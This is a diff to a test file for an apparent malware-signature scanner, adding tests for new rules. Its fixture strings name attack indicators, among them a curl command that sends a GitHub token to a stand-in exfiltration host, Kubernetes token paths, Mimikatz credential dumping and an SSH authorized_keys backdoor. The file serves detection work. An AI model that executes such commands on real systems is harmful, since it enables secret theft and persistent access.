@@ -181,7 +181,7 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 32u64)
+    assert(rep.rules_loaded == 36u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
@@ -211,7 +211,7 @@ test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macr
 test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     let s = std.bytes.of_str("\\\\.\\pipe\\msagent_1234 SharpHound.exe sekurlsa::logonpasswords secretsdump.py DemonInit bpf_probe_write_user http://169.254.169.254/latest/meta-data/ echo k >> ~/.ssh/authorized_keys")
     let r = scan_bytes_with_rules(s.view_of(), "ops.bin", [])
-    assert(r.rules_loaded == 32u64)
+    assert(r.rules_loaded == 36u64)
     assert(has_rule(r, "BYARA-025"))
     assert(has_rule(r, "BYARA-026"))
     assert(has_rule(r, "BYARA-027"))
@@ -244,4 +244,18 @@ test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     assert(has_rule(rep_p, "BYARA-ENTROPY-001"))
     let sarif = emit_sarif(rep_p)
     assert(sarif.contains("\"id\":\"BYARA-ENTROPY-001\""))
+}
+
+test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
+    let payload = std.bytes.of_str("sliverpb.Register\nVBoxGuest SbieDll.dll\ncurl -d $$GITHUB_TOKEN https://exfil.example\n/var/run/secrets/kubernetes.io/serviceaccount/token\n")
+    let r = scan_bytes_with_rules(payload.view_of(), "drop.bin", [])
+    assert(r.rules_loaded == 36u64)
+    assert(has_rule(r, "BYARA-033"))
+    assert(has_rule(r, "BYARA-034"))
+    assert(has_rule(r, "BYARA-035"))
+    assert(has_rule(r, "BYARA-036"))
+
+    let clean = std.bytes.of_str("IsDebuggerPresent only one marker\n")
+    let rc = scan_bytes_with_rules(clean.view_of(), "clean.bin", [])
+    assert(!has_rule(rc, "BYARA-034"))
 }
